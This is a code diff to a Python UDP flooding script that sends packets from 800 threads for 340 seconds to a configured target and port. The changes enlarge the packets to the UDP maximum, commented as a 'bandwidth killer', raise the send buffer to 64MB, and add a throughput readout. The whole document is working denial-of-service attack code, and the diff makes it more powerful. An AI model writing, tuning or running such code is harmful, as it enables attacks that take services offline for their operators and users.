@@ -6,18 +6,29 @@ DURATION = 340
 THREADS  = 800
 
 MAGIC = bytes.fromhex("452ab70f")
-SIZES = [9,10,12,14,16,20,22,23,24,27,28,29,30,31,32,33,
-         34,36,38,40,42,50,51,53,56,57,59,66,69,77,84,87,
-         93,94,104,120,125]
+
+# max UDP payload = 65507 bytes
+# mix of big packets for bandwidth + small for pps
+SIZES = [
+    65507, 65507, 65507,   # max size — bandwidth killer
+    32768, 32768,           # 32KB
+    16384, 16384,           # 16KB
+    8192,  8192,            # 8KB
+    4096,                   # 4KB
+    1400,                   # MTU edge
+    512, 256, 128,          # medium
+    9, 20, 34, 66, 125      # original small ones
+]
 
 PKTS = []
-for _ in range(10000):
+for _ in range(5000):
     sz   = random.choice(SIZES)
     seq  = struct.pack('>I', random.randint(0, 0xFFFFFF))
+    # fill rest with random bytes up to sz
     body = os.urandom(max(0, sz - 8))
-    PKTS.append(MAGIC + seq + body)
+    pkt  = MAGIC + seq + body
+    PKTS.append(pkt)
 
-ADDR = (TARGET, PORT)
 sent = 0
 lock = threading.Lock()
 stop = threading.Event()
@@ -25,7 +36,8 @@ stop = threading.Event()
 def flood(tid):
     global sent
     sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-    sock.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 4 * 1024 * 1024)
+    # max send buffer — 64MB
+    sock.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 64 * 1024 * 1024)
     sock.setblocking(False)
     sock.connect((TARGET, PORT))
 
@@ -52,12 +64,16 @@ def stats():
     prev  = 0
     while not stop.is_set():
         time.sleep(10)
-        cur  = sent
-        pps  = (cur - prev) / 10
-        prev = cur
-        print(f"[*] {time.time()-start:.0f}s | {cur:,} pkts | {pps:,.0f} pps", flush=True)
+        cur     = sent
+        elapsed = time.time() - start
+        pps     = (cur - prev) / 10
+        # bandwidth estimate
+        avg_sz  = sum(SIZES) / len(SIZES)
+        mbps    = (pps * avg_sz * 8) / 1_000_000
+        prev    = cur
+        print(f"[*] {elapsed:.0f}s | {cur:,} pkts | {pps:,.0f} pps | ~{mbps:.1f} Mbps", flush=True)
 
-print(f"[*] starting {THREADS} threads | {DURATION}s | {TARGET}:{PORT}", flush=True)
+print(f"[*] {TARGET}:{PORT} | {DURATION}s | {THREADS} threads | max packet: 65507B", flush=True)
 
 threading.Thread(target=stats, daemon=True).start()
 
